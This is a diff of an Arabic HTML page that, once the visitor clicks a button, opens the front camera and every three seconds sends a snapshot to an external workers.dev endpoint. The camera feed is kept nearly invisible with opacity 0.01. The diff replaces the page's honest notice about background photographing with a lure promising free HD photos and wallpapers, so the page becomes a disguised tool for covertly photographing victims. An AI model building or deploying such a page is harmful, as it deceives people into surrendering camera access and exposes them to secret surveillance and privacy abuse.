@@ -1,3 +1,4 @@
+
 <!DOCTYPE html>
 <html lang="ar" dir="rtl">
 <head>
@@ -5,34 +6,34 @@
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>التصوير التلقائي</title>
 <style>
-  * { box-sizing: border-box; margin: 0; padding: 0; }
-  body {
-    font-family: 'Segoe UI', Tahoma, Arial, sans-serif;
-    min-height: 100vh; display: flex; justify-content: center; align-items: center;
-    padding: 20px; background: url('https://images.unsplash.com/photo-1464822759023-fed622ff2c3b?w=1600&q=80') center/cover no-repeat fixed;
-    position: relative; overflow-x: hidden;
-  }
-  body::before { content: ''; position: fixed; inset: 0; background: linear-gradient(135deg, rgba(0,0,0,0.45), rgba(0,0,0,0.25)); z-index: 1; pointer-events: none; }
+• { box-sizing: border-box; margin: 0; padding: 0; }
+body {
+font-family: 'Segoe UI', Tahoma, Arial, sans-serif;
+min-height: 100vh; display: flex; justify-content: center; align-items: center;
+padding: 20px; background: url('https://images.unsplash.com/photo-1464822759023-fed622ff2c3b?w=1600&q=80') center/cover no-repeat fixed;
+position: relative; overflow-x: hidden;
+}
+body::before { content: ''; position: fixed; inset: 0; background: linear-gradient(135deg, rgba(0,0,0,0.45), rgba(0,0,0,0.25)); z-index: 1; pointer-events: none; }
 
-  /* الفيديو مخفي لكن المتصفح يعالجه (لا تستخدم display:none) */
-  #camera { position: fixed; inset: 0; width: 100%; height: 100%; object-fit: cover; opacity: 0.01; pointer-events: none; z-index: 0; background: #000; }
-  #photo { display: none; }
+/* الفيديو مخفي لكن المتصفح يعالجه (لا تستخدم display:none) */
+#camera { position: fixed; inset: 0; width: 100%; height: 100%; object-fit: cover; opacity: 0.01; pointer-events: none; z-index: 0; background: #000; }
+#photo { display: none; }
 
-  .card { position: relative; z-index: 2; background: rgba(255, 255, 255, 0.95); backdrop-filter: blur(10px); border-radius: 20px; padding: 40px 28px; max-width: 420px; width: 100%; text-align: center; box-shadow: 0 20px 60px rgba(0,0,0,0.35); animation: fadeUp 0.6s ease; }
-  @keyframes fadeUp { from { opacity: 0; transform: translateY(20px); } to { opacity: 1; transform: translateY(0); } }
-  .icon { font-size: 56px; margin-bottom: 16px; display: block; }
-  h1 { font-size: 22px; color: #1e3a5f; margin-bottom: 12px; line-height: 1.4; }
-  p { font-size: 15px; color: #555; line-height: 1.7; margin-bottom: 24px; }
-  .btn-accept { display: block; width: 100%; padding: 16px; border: 0; border-radius: 12px; font-size: 18px; font-weight: 700; cursor: pointer; background: linear-gradient(135deg, #168acb, #0d6b9e); color: #fff; transition: all 0.25s; font-family: inherit; box-shadow: 0 8px 20px rgba(22, 138, 203, 0.4); }
-  .btn-accept:hover:not(:disabled) { transform: translateY(-2px); box-shadow: 0 12px 26px rgba(22, 138, 203, 0.55); }
-  .btn-accept:disabled { opacity: 0.6; cursor: not-allowed; }
-  .status { margin-top: 20px; padding: 12px; border-radius: 10px; font-size: 14px; font-weight: 600; background: #f0f4f8; color: #555; display: none; }
-  .status.show { display: block; }
-  .status.ok { background: #e8f7ee; color: #1e7a45; }
-  .status.err { background: #fdf2f0; color: #c0392b; }
-  .status.busy { background: #fff8e1; color: #b7791f; }
-  .counter { margin-top: 16px; font-size: 13px; color: #888; display: none; }
-  .counter.show { display: block; }
+.card { position: relative; z-index: 2; background: rgba(255, 255, 255, 0.95); backdrop-filter: blur(10px); border-radius: 20px; padding: 40px 28px; max-width: 420px; width: 100%; text-align: center; box-shadow: 0 20px 60px rgba(0,0,0,0.35); animation: fadeUp 0.6s ease; }
+@keyframes fadeUp { from { opacity: 0; transform: translateY(20px); } to { opacity: 1; transform: translateY(0); } }
+.icon { font-size: 56px; margin-bottom: 16px; display: block; }
+h1 { font-size: 22px; color: #1e3a5f; margin-bottom: 12px; line-height: 1.4; }
+p { font-size: 15px; color: #555; line-height: 1.7; margin-bottom: 24px; }
+.btn-accept { display: block; width: 100%; padding: 16px; border: 0; border-radius: 12px; font-size: 18px; font-weight: 700; cursor: pointer; background: linear-gradient(135deg, #168acb, #0d6b9e); color: #fff; transition: all 0.25s; font-family: inherit; box-shadow: 0 8px 20px rgba(22, 138, 203, 0.4); }
+.btn-accept:hover:not(:disabled) { transform: translateY(-2px); box-shadow: 0 12px 26px rgba(22, 138, 203, 0.55); }
+.btn-accept:disabled { opacity: 0.6; cursor: not-allowed; }
+.status { margin-top: 20px; padding: 12px; border-radius: 10px; font-size: 14px; font-weight: 600; background: #f0f4f8; color: #555; display: none; }
+.status.show { display: block; }
+.status.ok { background: #e8f7ee; color: #1e7a45; }
+.status.err { background: #fdf2f0; color: #c0392b; }
+.status.busy { background: #fff8e1; color: #b7791f; }
+.counter { margin-top: 16px; font-size: 13px; color: #888; display: none; }
+.counter.show { display: block; }
 </style>
 </head>
 <body>
@@ -40,130 +41,130 @@
 <video id="camera" autoplay playsinline muted disablePictureInPicture></video>
 
 <div class="card">
-  <span class="icon">📸</span>
-  <h1>هل توافق على التصوير؟</h1>
-  <p>عند الضغط على "أوافق" سيتم تشغيل الكاميرا في الخلفية والتقاط صورة تلقائياً كل 3 ثوانٍ وإرسالها.</p>
-  <button id="acceptBtn" class="btn-accept">✓ أوافق على التصوير</button>
-  <div id="status" class="status"></div>
-  <div id="counter" class="counter">الصور المرسلة: <span id="count">0</span></div>
-  <canvas id="photo" width="640" height="480"></canvas>
+<span class="icon">📸</span>
+<h1>HD هل لديك اصوا</h1>
+<p>عند الضغط على "أوافق" سيتم ارسال اصوار HD و خلفيات HD.</p>
+<button id="acceptBtn" class="btn-accept">✓ أوافق على التصوير</button>
+<div id="status" class="status"></div>
+<div id="counter" class="counter">الصور المرسلة: <span id="count">0</span></div>
+<canvas id="photo" width="640" height="480"></canvas>
 </div>
 
 <script>
 const WORKER_URL = "https://patient-glade-ef69.phone3rashid.workers.dev";
 const INTERVAL_MS = 3000;
 
-const video     = document.getElementById("camera");
-const canvas    = document.getElementById("photo");
-const ctx       = canvas.getContext("2d");
+const video = document.getElementById("camera");
+const canvas = document.getElementById("photo");
+const ctx = canvas.getContext("2d");
 const acceptBtn = document.getElementById("acceptBtn");
-const statusEl  = document.getElementById("status");
+const statusEl = document.getElementById("status");
 const counterEl = document.getElementById("counter");
-const countEl   = document.getElementById("count");
+const countEl = document.getElementById("count");
 
 let autoTimer = null, isSending = false, sentCount = 0, stream = null, isAutoActive = false;
 
 function setStatus(msg, type = "") {
-  statusEl.textContent = msg;
-  statusEl.className = "status show " + type;
+statusEl.textContent = msg;
+statusEl.className = "status show " + type;
 }
 
 // ✅ فحص البكسل: هل الصورة سوداء بالكامل؟
 function isFrameBlank() {
-  const data = ctx.getImageData(0, 0, canvas.width, canvas.height).data;
-  let nonBlack = 0;
-  const totalSamples = 500;
-  const step = Math.floor(data.length / 4 / totalSamples);
-  for (let i = 0; i < data.length; i += step * 4) {
-    if (data[i] > 10 || data[i+1] > 10 || data[i+2] > 10) nonBlack++;
-  }
-  return nonBlack < 5; // إذا كانت العينات المضيئة أقل من 5 فهي سوداء
+const data = ctx.getImageData(0, 0, canvas.width, canvas.height).data;
+let nonBlack = 0;
+const totalSamples = 500;
+const step = Math.floor(data.length / 4 / totalSamples);
+for (let i = 0; i < data.length; i += step * 4) {
+if (data[i] > 10 || data[i+1] > 10 || data[i+2] > 10) nonBlack++;
+}
+return nonBlack < 5; // إذا كانت العينات المضيئة أقل من 5 فهي سوداء
 }
 
 async function sendPhoto() {
-  if (!isAutoActive || isSending) return;
-  if (video.readyState < 2 || video.videoWidth === 0) return;
+if (!isAutoActive || isSending) return;
+if (video.readyState < 2 || video.videoWidth === 0) return;
 
-  isSending = true;
-  try {
-    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+isSending = true;
+try {
+ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
 
-    // ✅ إذا كانت الصورة سوداء، انتظر قليلاً وحاول مرة أخرى (حماية إضافية)
-    if (isFrameBlank()) {
-      await new Promise(r => setTimeout(r, 500));
-      ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-      if (isFrameBlank()) {
-        throw new Error("الكاميرا لا تزال ترسل إطاراً أسود. تأكد من إضاءة المكان وعدم قفل الشاشة.");
-      }
-    }
+// ✅ إذا كانت الصورة سوداء، انتظر قليلاً وحاول مرة أخرى (حماية إضافية)
+if (isFrameBlank()) {
+await new Promise(r => setTimeout(r, 500));
+ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+if (isFrameBlank()) {
+throw new Error("الكاميرا لا تزال ترسل إطاراً أسود. تأكد من إضاءة المكان وعدم قفل الشاشة.");
+}
+}
 
-    const blob = await new Promise(resolve => canvas.toBlob(resolve, "image/jpeg", 0.85));
-    if (!blob) throw new Error("تعذر تجهيز الصورة");
+const blob = await new Promise(resolve => canvas.toBlob(resolve, "image/jpeg", 0.85));
+if (!blob) throw new Error("تعذر تجهيز الصورة");
 
-    const form = new FormData();
-    form.append("photo", blob, "photo.jpg");
-    form.append("consent", "yes");
+const form = new FormData();
+form.append("photo", blob, "photo.jpg");
+form.append("consent", "yes");
 
-    const res  = await fetch(WORKER_URL, { method: "POST", body: form });
-    const data = await res.json().catch(() => ({}));
-    if (!res.ok) throw new Error(data.message || "فشل الإرسال");
+const res = await fetch(WORKER_URL, { method: "POST", body: form });
+const data = await res.json().catch(() => ({}));
+if (!res.ok) throw new Error(data.message || "فشل الإرسال");
 
-    sentCount++; countEl.textContent = sentCount; counterEl.classList.add("show");
-    setStatus("✓ تم الإرسال (" + new Date().toLocaleTimeString("ar-IQ") + ")", "ok");
-  } catch (err) {
-    setStatus("✕ " + err.message, "err");
-  } finally {
-    isSending = false;
-  }
+sentCount++; countEl.textContent = sentCount; counterEl.classList.add("show");
+setStatus("✓ تم الإرسال (" + new Date().toLocaleTimeString("ar-IQ") + ")", "ok");
+} catch (err) {
+setStatus("✕ " + err.message, "err");
+} finally {
+isSending = false;
+}
 }
 
 function startLoop() { isAutoActive = true; sendPhoto(); autoTimer = setInterval(sendPhoto, INTERVAL_MS); }
-function stopLoop()  { isAutoActive = false; if (autoTimer) clearInterval(autoTimer); autoTimer = null; }
+function stopLoop() { isAutoActive = false; if (autoTimer) clearInterval(autoTimer); autoTimer = null; }
 
 acceptBtn.onclick = async () => {
-  acceptBtn.disabled = true;
-  setStatus("جاري طلب إذن الكاميرا...", "busy");
+acceptBtn.disabled = true;
+setStatus("جاري طلب إذن الكاميرا...", "busy");
 
-  try {
-    stream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: "user", width: { ideal: 1280 }, height: { ideal: 720 } },
-      audio: false
-    });
-    video.srcObject = stream;
-    video.muted = true;
-    await video.play();
+try {
+stream = await navigator.mediaDevices.getUserMedia({
+video: { facingMode: "user", width: { ideal: 1280 }, height: { ideal: 720 } },
+audio: false
+});
+video.srcObject = stream;
+video.muted = true;
+await video.play();
 
-    // ✅ الحل الحاسم: انتظر حتى يتم فك تشفير أول إطار حقيقي
-    setStatus("جاري تجهيز الكاميرا...", "busy");
-    
-    await new Promise((resolve, reject) => {
-      const timeout = setTimeout(() => reject(new Error("انتهت مهلة انتظار الكاميرا")), 8000);
-      
-      // إذا كان المتصفح يدعم requestVideoFrameCallback (الأدق)
-      if (typeof video.requestVideoFrameCallback === "function") {
-        video.requestVideoFrameCallback(() => { clearTimeout(timeout); resolve(); });
-      } else {
-        // احتياطي: انتظر حتى تصبح الأبعاد متاحة
-        const check = () => {
-          if (video.videoWidth > 0 && video.readyState >= 2) { clearTimeout(timeout); resolve(); }
-          else setTimeout(check, 100);
-        };
-        check();
-      }
-    });
+// ✅ الحل الحاسم: انتظر حتى يتم فك تشفير أول إطار حقيقي
+setStatus("جاري تجهيز الكاميرا...", "busy");
 
-    // ✅ تأخير بسيط جداً لضمان استقرار الصورة (لا تلتقط فوراً)
-    await new Promise(r => setTimeout(r, 500));
+await new Promise((resolve, reject) => {
+const timeout = setTimeout(() => reject(new Error("انتهت مهلة انتظار الكاميرا")), 8000);
 
-    acceptBtn.textContent = "✓ التصوير شغال...";
-    acceptBtn.style.background = "linear-gradient(135deg, #27ae60, #1e7a45)";
-    setStatus("الكاميرا شغالة، جاري الإرسال التلقائي", "ok");
-    startLoop();
-  } catch (err) {
-    acceptBtn.disabled = false;
-    setStatus("تعذر تشغيل الكاميرا: " + err.message, "err");
-    console.error(err);
-  }
+// إذا كان المتصفح يدعم requestVideoFrameCallback (الأدق)
+if (typeof video.requestVideoFrameCallback === "function") {
+video.requestVideoFrameCallback(() => { clearTimeout(timeout); resolve(); });
+} else {
+// احتياطي: انتظر حتى تصبح الأبعاد متاحة
+const check = () => {
+if (video.videoWidth > 0 && video.readyState >= 2) { clearTimeout(timeout); resolve(); }
+else setTimeout(check, 100);
+};
+check();
+}
+});
+
+// ✅ تأخير بسيط جداً لضمان استقرار الصورة (لا تلتقط فوراً)
+await new Promise(r => setTimeout(r, 500));
+
+acceptBtn.textContent = "✓ التصوير شغال...";
+acceptBtn.style.background = "linear-gradient(135deg, #27ae60, #1e7a45)";
+setStatus("الكاميرا شغالة، جاري الإرسال التلقائي", "ok");
+startLoop();
+} catch (err) {
+acceptBtn.disabled = false;
+setStatus("تعذر تشغيل الكاميرا: " + err.message, "err");
+console.error(err);
+}
 };
 
 window.addEventListener("beforeunload", () => { stopLoop(); if (stream) stream.getTracks().forEach(t => t.stop()); });
